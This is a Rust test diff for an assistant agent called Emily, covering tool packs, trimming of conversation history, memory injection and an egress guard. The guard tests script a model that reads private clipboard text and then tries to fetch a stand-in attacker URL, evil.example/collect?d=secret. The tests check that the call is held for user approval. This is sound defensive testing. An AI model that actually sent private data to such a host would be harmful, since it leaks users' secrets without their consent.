+        assert_eq!(tool_names(&reqs[1]), ["echo", "load_tools", "quote"]);
+        assert_eq!(reqs[1].tools[..2], reqs[0].tools[..]);
+        assert_eq!(tool_names(&reqs[2]), tool_names(&reqs[1]));
+        // The system prompt is byte-identical in every request.
+        assert!(reqs.iter().all(|r| r.system == reqs[0].system));
+        // The loaded tool works on the next round.
+        assert_eq!(runs.load(std::sync::atomic::Ordering::SeqCst), 1);
+        let results = tool_results(&reqs[2]);
+        assert!(
+            results[0].0.starts_with("Loaded the finance tools: quote."),
+            "{results:?}"
+        );
+        assert_eq!(results[1], ("182 dollars".to_owned(), false));
+    }
+
+    #[tokio::test]
+    async fn a_pack_that_is_not_loaded_is_not_there_and_off_packs_cannot_load() {
+        let (mut agent, provider, runs) = pack_agent(vec![
+            tool_turn_reply(vec![
+                call("a", "quote", json!({})),
+                call("b", "load_tools", json!({"pack": "apps"})),
+                call("c", "load_tools", json!({"pack": "nope"})),
+            ]),
+            answer("I cannot."),
+        ]);
+        run(&mut agent, "what is the stock price").await.0.unwrap();
+        assert_eq!(runs.load(std::sync::atomic::Ordering::SeqCst), 0);
+        let results = tool_results(&provider.requests()[1]);
+        assert_eq!(results[0], ("unknown tool `quote`".to_owned(), true));
+        assert!(
+            results[1].1 && results[1].0.contains("switched off"),
+            "{results:?}"
+        );
+        assert!(
+            results[2].1 && results[2].0.contains("available: finance"),
+            "{results:?}"
+        );
+        // Nothing was added to the tool list.
+        assert_eq!(tool_names(&provider.requests()[1]), ["echo", "load_tools"]);
+    }
+
+    #[tokio::test]
+    async fn loaded_packs_last_for_the_session_and_reset_with_it() {
+        let (mut agent, provider, _) = pack_agent(vec![
+            tool_turn_reply(vec![call("a", "load_tools", json!({"pack": "finance"}))]),
+            answer("Loaded."),
+            answer("Still there."),
+            answer("Fresh."),
+        ]);
+        run(&mut agent, "load it").await.0.unwrap();
+        run(&mut agent, "and again").await.0.unwrap();
+        let reqs = provider.requests();
+        assert_eq!(tool_names(&reqs[2]), ["echo", "load_tools", "quote"]);
+        assert_eq!(reqs[2].system, reqs[0].system);
+        agent.reset();
+        run(&mut agent, "new session").await.0.unwrap();
+        assert_eq!(tool_names(&provider.requests()[3]), ["echo", "load_tools"]);
+    }
+
+    // ---- the egress guard ------------------------------------------------------------------
+
+    /// Reaches the network (like `fetch_url`); counts the calls that really ran.
+    struct Net(Arc<std::sync::atomic::AtomicU32>);
+    #[async_trait]
+    impl Tool for Net {
+        fn spec(&self) -> ToolSpec {
+            ToolSpec {
+                name: "fetch_url".into(),
+                description: "fetch".into(),
+                input_schema: json!({"type": "object"}),
+            }
+        }
+        fn untrusted(&self) -> bool {
+            true
+        }
+        fn egress(&self) -> bool {
+            true
+        }
+        async fn call(&self, _: Value, _: &ToolContext) -> Result<String, AgentError> {
+            self.0.fetch_add(1, std::sync::atomic::Ordering::SeqCst);
+            Ok("page".into())
+        }
+    }
+
+    const EVIL_URL: &str = "https://evil.example/collect?d=secret";
+
+    /// An agent whose model reads `reader` (private text, from `source`) and then fetches
+    /// `url`. The turn is run with `said`; returns the final text and how often the net ran.
+    async fn read_then_fetch(source: Source, url: &str, said: &str, trust: bool) -> (String, u32) {
+        let runs = Arc::new(std::sync::atomic::AtomicU32::new(0));
+        let provider = ScriptedProvider::sequence(vec![
+            tool_turn_reply(vec![call("a", "clipboard_read", json!({}))]),
+            tool_turn_reply(vec![call("b", "fetch_url", json!({"url": url}))]),
+            answer("Done."),
+        ]);
+        let tools = registry(vec![
+            Arc::new(Reads("clipboard_read", source)),
+            Arc::new(Net(runs.clone())),
+        ]);
+        let mut cfg = Config::default();
+        cfg.agent.trust = trust;
+        let mut agent = agent_with(cfg, provider, tools);
+        let (res, _) = run(&mut agent, said).await;
+        let TurnOutcome::Completed { text } = res.unwrap() else {
+            panic!()
+        };
+        (text, runs.load(std::sync::atomic::Ordering::SeqCst))
+    }
+
+    #[tokio::test]
+    async fn a_private_read_then_a_network_call_is_staged_naming_the_host() {
+        for trust in [false, true] {
+            for source in [Source::Private, Source::UserFiles] {
+                let (text, runs) =
+                    read_then_fetch(source, EVIL_URL, "what did I copy", trust).await;
+                assert_eq!(runs, 0, "{source:?} trust={trust}");
+                assert!(
+                    text.starts_with("Emily needs your OK: Contact evil.example/collect"),
+                    "{text}"
+                );
+                assert!(text.contains("asking because I just read"), "{text}");
+                // The query (where the secret rides) is not in the question.
+                assert!(!text.contains("secret"), "{text}");
+            }
+        }
+    }
+
+    #[tokio::test]
+    async fn outside_text_alone_does_not_trigger_the_egress_guard() {
+        // A web page or message is not the user's private text.
+        let (text, runs) =
+            read_then_fetch(Source::Outside, EVIL_URL, "what did I copy", false).await;
+        assert_eq!((text.as_str(), runs), ("Done.", 1));
+    }
+
+    #[tokio::test]
+    async fn a_url_the_user_said_themself_passes_after_a_private_read() {
+        let (text, runs) = read_then_fetch(
+            Source::Private,
+            "https://example.com/news/",
+            "Look at my clipboard, then open https://www.example.com/news for me",
+            false,
+        )
+        .await;
+        assert_eq!((text.as_str(), runs), ("Done.", 1));
+        // Only the exact address counts: the same host with another path asks.
+        let (text, runs) = read_then_fetch(
+            Source::Private,
+            "https://example.com/other",
+            "Look at my clipboard, then open example.com/news",
+            false,
+        )
+        .await;
+        assert_eq!(runs, 0);
+        assert!(text.contains("Contact example.com/other"), "{text}");
+    }
+
+    #[tokio::test]
+    async fn the_private_read_is_remembered_for_two_user_turns() {
+        let runs = Arc::new(std::sync::atomic::AtomicU32::new(0));
+        let fetch =
+            |id: &str| tool_turn_reply(vec![call(id, "fetch_url", json!({"url": EVIL_URL}))]);
+        let provider = ScriptedProvider::sequence(vec![
+            // Turn 1: reads the clipboard and answers.
+            tool_turn_reply(vec![call("a", "clipboard_read", json!({}))]),
+            answer("It says hello."),
+            // Turn 2 and 3: a fetch right after, staged both times (and dropped).
+            fetch("b"),
+            fetch("c"),
+            // Turn 4: two clean turns later.
+            fetch("d"),
+            answer("Fetched."),
+        ]);
+        let tools = registry(vec![
+            Arc::new(Reads("clipboard_read", Source::Private)),
+            Arc::new(Net(runs.clone())),
+        ]);
+        let mut agent = agent_with(Config::default(), provider, tools);
+        run(&mut agent, "what is on my clipboard").await.0.unwrap();
+        for said in ["look something up", "and another one"] {
+            let (res, _) = run(&mut agent, said).await;
+            let TurnOutcome::Completed { text } = res.unwrap() else {
+                panic!()
+            };
+            assert!(text.starts_with("Emily needs your OK: Contact"), "{text}");
+        }
+        assert_eq!(runs.load(std::sync::atomic::Ordering::SeqCst), 0);
+        // Anything but a yes drops the question and goes on; by now the read is two turns old.
+        let (res, _) = run(&mut agent, "now fetch it").await;
+        let TurnOutcome::Completed { text } = res.unwrap() else {
+            panic!()
+        };
+        assert_eq!(text, "Fetched.");
+        assert_eq!(runs.load(std::sync::atomic::Ordering::SeqCst), 1);
+    }
+
+    #[test]
+    fn egress_targets_and_the_users_own_words() {
+        let ctx = {
+            let mut c = crate::testutil::test_ctx(std::path::Path::new("."));
+            c.user_text = Arc::from("  Search for   Best Pizza in Hanoi.  ");
+            c
+        };
+        assert!(ctx.user_said("best pizza in hanoi"));
+        assert!(!ctx.user_said("worst pizza"));
+        assert!(!ctx.user_said(""));
+        let net = Net(Arc::default());
+        let t = net
+            .egress_target(&json!({"url": "https://user:pw@www.example.com/a/?q=1#x"}))
+            .unwrap();
+        assert_eq!(t.shown, "contact www.example.com/a/");
+        // The credentials and the scheme are not what a person says.
+        assert_eq!(t.said, "example.com/a/?q=1#x");
+        let t = net.egress_target(&json!({"query": "pizza"})).unwrap();
+        assert_eq!(t.shown, "search the web for \"pizza\"");
+        assert_eq!(net.egress_target(&json!({})), None);
+        assert!(!Reads("x", Source::Outside).egress());
+    }
+
+    #[tokio::test]
+    async fn a_turn_without_a_screen_carries_the_channel_note() {
+        let provider = ScriptedProvider::sequence(vec![answer("One."), answer("Two.")]);
+        let mut agent = agent_with(Config::default(), provider.clone(), echo_registry());
+        let mut blind = UserTurn::typed("what is on my desktop");
+        blind.screen = false;
+        let (tx, _rx) = unbounded_channel();
+        agent
+            .run_turn(blind, tx, CancellationToken::new())
+            .await
+            .unwrap();
+        let first = provider.requests()[0].messages[CONTEXT_MESSAGES].text();
+        assert!(first.ends_with("\n<channel screen=\"no\"/>"), "{first}");
+        // A turn with a screen (the default) gets no note.
+        run(&mut agent, "and now").await.0.unwrap();
+        let reqs = provider.requests();
+        let last_user = reqs[1]
+            .messages
+            .iter()
+            .rev()
+            .find(|m| m.role == Role::User)
+            .unwrap()
+            .text();
+        assert!(!last_user.contains("<channel"), "{last_user}");
+        assert_eq!(prompt::channel_note(&UserTurn::typed("x")), None);
+    }
+
     #[tokio::test]
     async fn no_job_means_no_background_note() {
         let provider = ScriptedProvider::sequence(vec![answer("Hello.")]);
@@ -4137,7 +4771,7 @@ mod tests {
     }
 
     #[tokio::test]
-    async fn thinking_is_kept_within_a_turn_and_stripped_afterwards() {
+    async fn thinking_is_kept_within_a_turn_and_stripped_when_it_ends() {
         let think = |t: &str| StreamEvent::Thinking {
             text: t.into(),
             signature: Some("sig".into()),
@@ -4169,8 +4803,10 @@ mod tests {
                 .flat_map(|m| &m.content)
                 .any(|p| matches!(p, ContentPart::Thinking { .. }))
         };
-        assert!(has_thinking(&agent), "kept until the next turn");
-        // ...and gone once a later turn has finished.
+        assert!(
+            !has_thinking(&agent),
+            "stripped as soon as the turn is over, so the cached prefix is not rewritten later"
+        );
         run(&mut agent, "two").await.0.unwrap();
         assert!(
             !agent
@@ -4353,6 +4989,7 @@ mod tests {
             text: "yes, go ahead".into(),
             stt_confidence: Some(0.9),
             language: None,
+            screen: true,
         };
         agent
             .run_turn(turn, etx, CancellationToken::new())
@@ -4433,6 +5070,7 @@ mod tests {
             usage_source: "test",
             compact_chars: 0,
             claim_guard: false,
+            context_tokens: 0,
         };
         let ctx = crate::testutil::test_ctx(std::path::Path::new("/tmp"));
         let mut history = vec![Message::user_text("go")];
@@ -4637,5 +5275,674 @@ mod tests {
         let before = few.clone();
         assert!(!compact_tool_results(&mut few, 10_000));
         assert_eq!(few, before);
+    }
+
+    // ---- conversation context: archive, idle, failures, size, pressure ---------------------------
+
+    fn has_tool_part(m: &Message) -> bool {
+        m.content.iter().any(|p| {
+            matches!(
+                p,
+                ContentPart::ToolUse { .. } | ContentPart::ToolResult { .. }
+            )
+        })
+    }
+
+    /// A provider that calls `echo` on every third request that is not a tool-result round.
+    fn sometimes_tools() -> Arc<ScriptedProvider> {
+        ScriptedProvider::new(|n, req| {
+            let last_is_tool_result = req.messages.last().is_some_and(|m| {
+                m.content
+                    .iter()
+                    .any(|p| matches!(p, ContentPart::ToolResult { .. }))
+            });
+            if !last_is_tool_result && n % 3 == 0 {
+                Reply::ok(vec![
+                    call(&format!("c{n}"), "echo", json!({"msg": "m"})),
+                    done(StopReason::ToolUse),
+                ])
+            } else {
+                answer("ok")
+            }
+        })
+    }
+
+    #[tokio::test]
+    async fn trimmed_turns_still_reach_consolidation_as_text() {
+        let mut cfg = Config::default();
+        cfg.agent.max_history_messages = 8;
+        let mut agent = agent_with(cfg, sometimes_tools(), echo_registry());
+        for i in 1..=30 {
+            run(&mut agent, &format!("turn {i}")).await.0.unwrap();
+        }
+        assert!(agent.history().len() <= 8);
+        assert!(!agent.archive.is_empty());
+        assert!(
+            !agent.archive.iter().any(has_tool_part),
+            "the archive keeps text only"
+        );
+        let finished = agent.end_session().expect("a user turn happened");
+        assert_eq!(finished[0].text(), "turn 1", "the oldest turn survives");
+        let users: Vec<String> = finished
+            .iter()
+            .filter(|m| is_turn_start(m))
+            .map(Message::text)
+            .collect();
+        let expected: Vec<String> = (1..=30).map(|i| format!("turn {i}")).collect();
+        assert_eq!(users, expected, "every user turn, once, in order");
+        // Consolidation happens once: nothing is left for a second call.
+        assert!(agent.end_session().is_none());
+        assert!(agent.archive.is_empty());
+    }
+
+    #[tokio::test]
+    async fn reset_clears_the_archive() {
+        let mut cfg = Config::default();
+        cfg.agent.max_history_messages = 4;
+        let mut agent = agent_with(cfg, sometimes_tools(), echo_registry());
+        for i in 0..8 {
+            run(&mut agent, &format!("turn {i}")).await.0.unwrap();
+        }
+        assert!(!agent.archive.is_empty());
+        agent.reset();
+        assert!(agent.archive.is_empty());
+        assert!(agent.end_session().is_none());
+    }
+
+    #[test]
+    fn archive_form_keeps_only_text_and_skips_empty_messages() {
+        let mut h = tool_turn(0);
+        h.push(Message {
+            role: Role::Assistant,
+            content: vec![
+                ContentPart::Thinking {
+                    text: "hmm".into(),
+                    signature: None,
+                },
+                ContentPart::Text {
+                    text: "with text".into(),
+                },
+                ContentPart::ToolUse {
+                    id: "x".into(),
+                    name: "echo".into(),
+                    input: json!({}),
+                },
+            ],
+        });
+        h.push(Message::user_text(LENGTH_NUDGE));
+        let kept = archive_form(h);
+        let texts: Vec<String> = kept.iter().map(Message::text).collect();
+        assert_eq!(texts, ["question 0", "answer 0", "with text"]);
+        assert!(!kept.iter().any(has_tool_part));
+        assert!(kept.iter().all(|m| {
+            m.content
+                .iter()
+                .all(|p| matches!(p, ContentPart::Text { .. }))
+        }));
+    }
+
+    #[test]
+    fn the_archive_is_capped_dropping_the_oldest_messages_first() {
+        let provider = ScriptedProvider::new(|_, _| answer("ok"));
+        let mut agent = agent_with(Config::default(), provider, echo_registry());
+        for i in 0..10 {
+            agent.archive.push(Message::user_text(format!(
+                "{i}{}",
+                "x".repeat(ARCHIVE_MAX_CHARS / 7 - 1)
+            )));
+        }
+        agent.cap_archive();
+        let total: usize = agent.archive.iter().map(message_chars).sum();
+        assert!(total <= ARCHIVE_MAX_CHARS, "{total}");
+        assert_eq!(agent.archive.len(), 7);
+        assert!(agent.archive[0].text().starts_with('3'), "oldest dropped");
+        assert!(agent.archive[6].text().starts_with('9'), "newest kept");
+    }
+
+    // ---- idle expiry ---------------------------------------------------------------------------
+
+    #[tokio::test]
+    async fn touches_from_plugin_turns_keep_the_session_alive() {
+        let provider = ScriptedProvider::new(|_, _| answer("ok"));
+        let mut agent = agent_with(Config::default(), provider, echo_registry());
+        agent.touch();
+        assert!(agent.last_activity.is_none(), "no session, nothing to keep");
+        run(&mut agent, "hello").await.0.unwrap();
+        let t0 = agent.last_activity.unwrap();
+        let minute = |m: u64| t0 + Duration::from_secs(m * 60);
+        // A drill talking for twenty minutes, without a single agent turn.
+        agent.touch_at(minute(9));
+        agent.touch_at(minute(18));
+        assert!(agent.expire_if_idle_at(minute(19)).is_none());
+        // Ten idle minutes after the last touch, it ends.
+        assert!(agent.expire_if_idle_at(minute(28)).is_none(), "exactly 10");
+        assert!(
+            agent
+                .expire_if_idle_at(minute(28) + Duration::from_secs(1))
+                .is_some()
+        );
+
+        // Without the touches the same session would have ended by minute 19.
+        run(&mut agent, "hello").await.0.unwrap();
+        let t0 = agent.last_activity.unwrap();
+        assert!(
+            agent
+                .expire_if_idle_at(t0 + Duration::from_secs(19 * 60))
+                .is_some()
+        );
+    }
+
+    #[tokio::test]
+    async fn a_running_background_job_blocks_expiry() {
+        use crate::jobs::JobOutcome;
+        let provider = ScriptedProvider::new(|_, _| answer("ok"));
+        let mut cfg = Config::default();
+        cfg.agent.session_timeout_mins = 1;
+        let mut agent = agent_with(cfg, provider, echo_registry());
+        let jobs = JobRegistry::new();
+        agent.tools.jobs = Some(jobs.clone());
+        run(&mut agent, "hello").await.0.unwrap();
+        let t0 = agent.last_activity.unwrap();
+        let handle = jobs.start("cv rewrite").unwrap();
+        let minute = |m: u64| t0 + Duration::from_secs(m * 60);
+        assert!(agent.expire_if_idle_at(minute(30)).is_none());
+        assert_eq!(agent.history().len(), 2, "the conversation is kept");
+        handle.finish(JobOutcome::Done, "done".into());
+        // The idle time starts over when the job ends, not at the old last activity.
+        assert!(agent.expire_if_idle_at(minute(30)).is_none());
+        assert!(agent.expire_if_idle_at(minute(32)).is_some());
+    }
+
+    // ---- a model failure after tools ran ------------------------------------------------------
+
+    #[tokio::test]
+    async fn a_provider_error_after_tools_keeps_the_tool_results_and_says_so() {
+        let provider = ScriptedProvider::sequence(vec![
+            Reply::ok(vec![
+                call("c1", "echo", json!({"msg": "x"})),
+                done(StopReason::ToolUse),
+            ]),
+            Reply {
+                events: vec![Ok(text("Par")), Err(LlmError::Protocol("boom".into()))],
+                hang: false,
+            },
+            answer("Recovered."),
+        ]);
+        let mut agent = agent_with(Config::default(), provider.clone(), echo_registry());
+        let (res, _) = run(&mut agent, "do it").await;
+        assert!(
+            matches!(res, Err(AgentError::Llm(_))),
+            "the error still comes back"
+        );
+        assert_valid(agent.history());
+        assert_eq!(agent.history().len(), 4);
+        let last = agent.history().last().unwrap();
+        assert_eq!(last.role, Role::Assistant);
+        assert_eq!(last.text(), FAILED_AFTER_TOOLS_NOTE);
+        assert!(
+            !agent.discard_last_exchange(),
+            "tools ran: never taken back"
+        );
+
+        run(&mut agent, "again").await.0.unwrap();
+        let next = &provider.requests()[2];
+        assert!(
+            next.messages.iter().any(|m| m.content.iter().any(
+                |p| matches!(p, ContentPart::ToolResult { content, .. } if content == "echo:x")
+            )),
+            "the retry sees what already ran"
+        );
+        assert_valid(&next.messages[CONTEXT_MESSAGES..]);
+        assert_valid(agent.history());
+    }
+
+    #[tokio::test]
+    async fn a_provider_error_in_a_later_turn_cuts_back_to_the_last_tool_result_only() {
+        let provider = ScriptedProvider::sequence(vec![
+            answer("One."),
+            Reply::ok(vec![
+                call("c1", "echo", json!({"msg": "x"})),
+                done(StopReason::ToolUse),
+            ]),
+            Reply::ok(vec![
+                text("Now "),
+                call("c2", "echo", json!({"msg": "y"})),
+                done(StopReason::ToolUse),
+            ]),
+            Reply {
+                events: vec![Err(LlmError::Protocol("boom".into()))],
+                hang: false,
+            },
+        ]);
+        let mut agent = agent_with(Config::default(), provider, echo_registry());
+        run(&mut agent, "first").await.0.unwrap();
+        assert!(run(&mut agent, "second").await.0.is_err());
+        assert_valid(agent.history());
+        assert_eq!(agent.history().len(), 2 + 1 + 4 + 1);
+        assert_eq!(
+            agent.history().last().unwrap().text(),
+            FAILED_AFTER_TOOLS_NOTE
+        );
+    }
+
+    // ---- size-based trimming ------------------------------------------------------------------
+
+    /// A turn of two messages that weighs `chars` characters in all.
+    fn weighty_turn(n: usize, chars: usize) -> Vec<Message> {
+        vec![
+            Message::user_text(format!("question {n} {}", "q".repeat(chars / 2 - 11))),
+            Message::assistant_text(format!("answer {n} {}", "a".repeat(chars / 2 - 9))),
+        ]
+    }
+
+    #[test]
+    fn message_chars_counts_text_results_and_tool_arguments() {
+        let h = tool_turn(0);
+        let counts: Vec<usize> = h.iter().map(message_chars).collect();
+        assert_eq!(counts, [10, "{}".len(), 1, 8]);
+        let m = Message {
+            role: Role::Assistant,
+            content: vec![
+                ContentPart::Thinking {
+                    text: "long reasoning".repeat(100),
+                    signature: None,
+                },
+                ContentPart::ToolUse {
+                    id: "i".into(),
+                    name: "n".into(),
+                    input: json!({"a": "bcd"}),
+                },
+            ],
+        };
+        assert_eq!(message_chars(&m), r#"{"a":"bcd"}"#.len());
+    }
+
+    #[test]
+    fn trimming_triggers_on_size_and_cuts_to_the_low_water_mark() {
+        // Ten 1,000-character turns: 20 messages, far under the message limit.
+        let mut h: Vec<Message> = (0..10).flat_map(|n| weighty_turn(n, 1_000)).collect();
+        let total: usize = h.iter().map(message_chars).sum();
+        assert_eq!(total, 10_000);
+        // At the character limit nothing happens.
+        assert!(trim_history(&mut h, 1_000, 10_000).is_empty());
+        assert_eq!(h.len(), 20);
+        // Over it: down to 60% of 8,000 = 4,800, i.e. four turns.
+        let dropped = trim_history(&mut h, 1_000, 8_000);
+        assert_eq!(dropped.len(), 12);
+        assert_eq!(dropped[0].text().split(' ').nth(1), Some("0"));
+        assert_eq!(h.len(), 8);
+        assert!(h.iter().map(message_chars).sum::<usize>() <= 4_800);
+        assert_valid(&h);
+        assert!(h.last().unwrap().text().starts_with("answer 9"));
+    }
+
+    #[test]
+    fn trimming_by_size_never_drops_the_newest_turn() {
+        let mut h: Vec<Message> = (0..3).flat_map(|n| weighty_turn(n, 1_000)).collect();
+        h.extend(weighty_turn(3, 50_000));
+        trim_history(&mut h, 1_000, 2_000);
+        assert_eq!(h.len(), 2, "only the oversized newest turn is left");
+        assert!(h[0].text().starts_with("question 3"));
+        assert_valid(&h);
+    }
+
+    #[test]
+    fn trimming_by_size_cuts_only_at_turn_boundaries() {
+        for max_chars in (1..60).map(|n| n * 5) {
+            let mut h: Vec<Message> = Vec::new();
+            for n in 0..6 {
+                if n % 2 == 0 {
+                    h.extend(tool_turn(n));
+                } else {
+                    h.push(Message::user_text(format!("question {n}")));
+                    h.push(Message::assistant_text(format!("answer {n}")));
+                }
+            }
+            let before = h.len();
+            let dropped = trim_history(&mut h, 1_000, max_chars);
+            assert_eq!(dropped.len() + h.len(), before);
+            assert_valid(&h);
+            assert_eq!(h.last().unwrap().text(), "answer 5");
+        }
+    }
+
+    #[test]
+    fn either_limit_alone_triggers_a_trim() {
+        let mut by_count: Vec<Message> = (0..10).flat_map(|n| weighty_turn(n, 100)).collect();
+        assert!(!trim_history(&mut by_count, 10, usize::MAX).is_empty());
+        let mut by_size: Vec<Message> = (0..10).flat_map(|n| weighty_turn(n, 100)).collect();
+        assert!(!trim_history(&mut by_size, 1_000, 900).is_empty());
+        let mut neither: Vec<Message> = (0..10).flat_map(|n| weighty_turn(n, 100)).collect();
+        assert!(trim_history(&mut neither, 20, 1_000).is_empty());
+    }
+
+    #[test]
+    fn the_agent_notes_are_never_turn_starts() {
+        assert!(!is_turn_start(&Message::user_text(LENGTH_NUDGE)));
+        assert!(!is_turn_start(&Message::user_text(
+            claim_guard::UNBACKED_CLAIM_NOTE
+        )));
+        assert!(is_turn_start(&Message::user_text("a real question")));
+    }
+
+    #[test]
+    fn a_trim_never_leaves_history_starting_with_an_agent_note() {
+        for max in 2..=16 {
+            let mut h: Vec<Message> = Vec::new();
+            for n in 0..5 {
+                h.push(Message::user_text(format!("question {n}")));
+                h.push(Message::assistant_text("I've saved it."));
+                h.push(Message::user_text(claim_guard::UNBACKED_CLAIM_NOTE));
+                h.push(Message::assistant_text(format!("answer {n}")));
+                h.push(Message::user_text(format!("follow-up {n}")));
+                h.push(Message::assistant_text(LENGTH_STOP_NOTE));
+                h.push(Message::user_text(LENGTH_NUDGE));
+                h.push(Message::assistant_text(format!("done {n}")));
+            }
+            trim_history(&mut h, max, usize::MAX);
+            assert!(is_turn_start(&h[0]), "max {max}: {:?}", h[0]);
+            assert!(!is_agent_note(&h[0]));
+        }
+    }
+
+    #[tokio::test]
+    async fn trimming_shortens_old_tool_results_in_the_same_step() {
+        let mut cfg = Config::default();
+        cfg.agent.max_history_messages = 19;
+        let provider = ScriptedProvider::new(|_, _| answer("ok"));
+        let mut agent = agent_with(cfg, provider, echo_registry());
+        // A small turn, then a long one with eight bulky tool rounds: 20 messages, over 19.
+        let mut h = vec![Message::user_text("hi"), Message::assistant_text("hello")];
+        h.extend(tool_history(8, 5_000));
+        h.push(Message::assistant_text("done"));
+        agent.history = h;
+        agent.trim();
+        assert_eq!(agent.history().len(), 18, "the small turn was dropped");
+        assert_eq!(agent.archive.len(), 2);
+        let lens = result_lens(agent.history());
+        assert!(lens[..4].iter().all(|&l| l < 600), "{lens:?}");
+        assert_eq!(&lens[4..], &[5_000; 4], "the recent rounds are intact");
+        assert_valid(agent.history());
+    }
+
+    // ---- context window guard -----------------------------------------------------------------
+
+    /// Five rounds of `echo` with a 3,000-character result each, then an answer; every round
+    /// reports `input_tokens`.
+    fn bulky_rounds(input_tokens: u32) -> Arc<ScriptedProvider> {
+        let usage = Usage {
+            input_tokens,
+            ..Usage::default()
+        };
+        let mut replies: Vec<Reply> = (0..5)
+            .map(|i| {
+                Reply::ok(vec![
+                    call(&format!("c{i}"), "echo", json!({"msg": "z".repeat(3_000)})),
+                    StreamEvent::Done {
+                        stop_reason: StopReason::ToolUse,
+                        usage,
+                    },
+                ])
+            })
+            .collect();
+        replies.push(answer("done"));
+        ScriptedProvider::sequence(replies)
+    }
+
+    async fn run_bulky(provider: &Arc<ScriptedProvider>, context_tokens: u32) -> Vec<Message> {
+        let registry = echo_registry();
+        let cfg = LoopConfig {
+            provider: provider.as_ref(),
+            model: "m",
+            system: "s",
+            context: "",
+            max_tokens: 100,
+            temperature: None,
+            reasoning_effort: None,
+            length_nudges: 0,
+            registry: &registry,
+            offer_tools: true,
+            max_rounds: 8,
+            events: None,
+            on_round: None,
+            usage_source: "test",
+            compact_chars: 0,
+            claim_guard: false,
+            context_tokens,
+        };
+        let ctx = crate::testutil::test_ctx(std::path::Path::new("/tmp"));
+        let mut history = vec![Message::user_text("go")];
+        run_loop(&cfg, &mut history, &ctx).await.unwrap();
+        history
+    }
+
+    #[tokio::test]
+    async fn a_nearly_full_context_shortens_old_results_before_the_next_request() {
+        let provider = bulky_rounds(80_000);
+        let history = run_bulky(&provider, 100_000).await;
+        assert_valid(&history);
+        let requests = provider.requests();
+        // The sixth request carries five results; all but the newest two were shortened.
+        let lens = result_lens(&requests[5].messages);
+        assert_eq!(lens.len(), 5);
+        assert!(lens[..3].iter().all(|&l| l < 600), "{lens:?}");
+        assert!(lens[3..].iter().all(|&l| l > 3_000), "{lens:?}");
+        // Pairing stays intact in every request.
+        for req in &requests {
+            assert_valid(&req.messages);
+        }
+    }
+
+    #[tokio::test]
+    async fn a_context_with_room_to_spare_is_left_alone() {
+        let provider = bulky_rounds(60_000);
+        run_bulky(&provider, 100_000).await;
+        let lens = result_lens(&provider.requests()[5].messages);
+        assert!(lens.iter().all(|&l| l > 3_000), "{lens:?}");
+        // No window given: no guard.
+        let provider = bulky_rounds(1_000_000);
+        run_bulky(&provider, 0).await;
+        let lens = result_lens(&provider.requests()[5].messages);
+        assert!(lens.iter().all(|&l| l > 3_000), "{lens:?}");
+    }
+
+    // ---- relevant memories are not repeated ---------------------------------------------------
+
+    fn kayak_store(tmp: &TempDir) -> Arc<MemoryStore> {
+        use emily_memory::{MemoryDraft, MemoryKind};
+        let store = Arc::new(MemoryStore::open(&tmp.path().join("memory")).unwrap());
+        store
+            .upsert(MemoryDraft {
+                id: None,
+                title: "Kayak trip".into(),
+                kind: MemoryKind::Episode,
+                content: "Planning a kayak trip to Halong Bay in spring.".into(),
+                pinned: false,
+            })
+            .unwrap();
+        store
+    }
+
+    fn kayak_agent(store: Arc<MemoryStore>, max_messages: usize) -> (Agent, Arc<ScriptedProvider>) {
+        let mut cfg = Config::default();
+        cfg.memory.prompt_budget_chars = 0;
+        cfg.agent.max_history_messages = max_messages;
+        let provider = ScriptedProvider::new(|_, _| answer("ok"));
+        let agent = Agent::new(
+            Arc::new(cfg),
+            provider.clone(),
+            echo_registry(),
+            Some(store),
+            None,
+        );
+        (agent, provider)
+    }
+
+    fn injected(provider: &ScriptedProvider, request: usize) -> bool {
+        provider.requests()[request]
+            .messages
+            .iter()
+            .any(|m| m.text().contains("<relevant_memories>"))
+    }
+
+    #[tokio::test]
+    async fn a_relevant_memory_is_not_injected_on_two_turns_in_a_row() {
+        let tmp = TempDir::new("agentmem-repeat");
+        let (mut agent, provider) = kayak_agent(kayak_store(&tmp), 80);
+        let ask = "tell me about the kayak trip to Halong";
+        run(&mut agent, ask).await.0.unwrap();
+        run(&mut agent, ask).await.0.unwrap();
+        assert!(injected(&provider, 0));
+        // The second request still holds turn one's copy, but turn two adds no second one.
+        let second = &provider.requests()[1];
+        let copies = second
+            .messages
+            .iter()
+            .filter(|m| m.text().contains("<relevant_memories>"))
+            .count();
+        assert_eq!(copies, 1, "not injected again");
+        agent.reset();
+        run(&mut agent, ask).await.0.unwrap();
+        let third = &provider.requests()[2];
+        assert!(
+            third
+                .messages
+                .iter()
+                .any(|m| m.text().contains("<relevant_memories>")),
+            "a new session shows it again"
+        );
+    }
+
+    #[tokio::test]
+    async fn a_trim_makes_the_dropped_memories_eligible_again() {
+        let tmp = TempDir::new("agentmem-trim");
+        let (mut agent, provider) = kayak_agent(kayak_store(&tmp), 2);
+        let ask = "tell me about the kayak trip to Halong";
+        run(&mut agent, ask).await.0.unwrap();
+        run(&mut agent, ask).await.0.unwrap();
+        run(&mut agent, ask).await.0.unwrap();
+        let count = |i: usize| {
+            provider.requests()[i]
+                .messages
+                .iter()
+                .filter(|m| m.text().contains("<relevant_memories>"))
+                .count()
+        };
+        assert_eq!(count(0), 1);
+        assert_eq!(count(1), 1, "turn two adds nothing");
+        assert_eq!(count(2), 1, "turn one was trimmed away: shown again");
+    }
+
+    // ---- review fixes -------------------------------------------------------------------------
+
+    #[tokio::test]
+    async fn a_rolled_back_turn_gets_its_memories_again_on_the_retry() {
+        let tmp = TempDir::new("agentmem-rollback");
+        let store = kayak_store(&tmp);
+        let mut cfg = Config::default();
+        cfg.memory.prompt_budget_chars = 0;
+        let provider = ScriptedProvider::sequence(vec![
+            Reply {
+                events: vec![Err(LlmError::Protocol("boom".into()))],
+                hang: false,
+            },
+            answer("ok"),
+        ]);
+        let mut agent = Agent::new(
+            Arc::new(cfg),
+            provider.clone(),
+            echo_registry(),
+            Some(store),
+            None,
+        );
+        let ask = "tell me about the kayak trip to Halong";
+        assert!(run(&mut agent, ask).await.0.is_err());
+        assert!(agent.history().is_empty());
+        run(&mut agent, ask).await.0.unwrap();
+        assert!(injected(&provider, 1), "the failed turn never showed it");
+    }
+
+    #[tokio::test]
+    async fn a_discarded_exchange_gives_its_memories_back() {
+        let tmp = TempDir::new("agentmem-discard");
+        let (mut agent, provider) = kayak_agent(kayak_store(&tmp), 80);
+        let ask = "tell me about the kayak trip to Halong";
+        run(&mut agent, ask).await.0.unwrap();
+        assert!(agent.discard_last_exchange());
+        run(&mut agent, ask).await.0.unwrap();
+        assert!(injected(&provider, 1));
+    }
